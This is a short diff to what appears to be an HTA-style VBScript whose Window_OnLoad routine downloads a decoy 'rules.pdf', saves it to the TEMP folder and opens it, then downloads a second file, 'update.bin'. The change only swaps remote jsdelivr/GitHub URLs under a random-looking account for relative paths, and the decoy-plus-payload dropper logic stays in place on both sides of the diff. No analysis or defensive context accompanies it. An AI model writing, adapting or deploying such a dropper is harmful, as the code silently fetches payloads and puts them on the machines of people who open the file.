@@ -13,7 +13,7 @@ Sub Window_OnLoad
   t = sh.ExpandEnvironmentStrings("%TEMP%") & "\"
 
   Set x = CreateObject("MSXML2.XMLHTTP")
-  x.Open "GET", "https://cdn.jsdelivr.net/gh/dfssdfsdffdsdffsd/media-kit@main/rules.pdf", False
+  x.Open "GET", "rules.pdf", False
   x.Send
   If x.Status = 200 Then
     Set s = CreateObject("ADODB.Stream")
@@ -26,7 +26,7 @@ Sub Window_OnLoad
     sh.Run "explorer.exe """ & t & "447.pdf""", 1, False
   End If
 
-  x.Open "GET", "https://cdn.jsdelivr.net/gh/dfssdfsdffdsdffsd/media-kit@main/update.bin", False
+  x.Open "GET", "update.bin", False
   x.Send
   If x.Status = 200 Then
     Set s = CreateObject("ADODB.Stream")
